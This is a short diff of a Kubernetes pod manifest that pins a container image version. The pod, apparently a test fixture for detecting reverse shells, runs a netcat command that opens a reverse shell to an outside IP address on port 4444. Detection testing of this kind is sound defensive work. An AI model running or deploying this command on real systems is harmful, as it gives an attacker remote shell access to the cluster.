@@ -6,7 +6,7 @@ spec:
   restartPolicy: Never
   containers:
   - name: netcat-reverse-shell-execution
-    image: angelrita/base-ubuntu:latest
+    image: angelrita/base-ubuntu:1.0.0
     #imagePullPolicy: Never
     command: ['sh']
     args: ['-c', 'nc -e /bin/bash 10.113.107.226 4444']
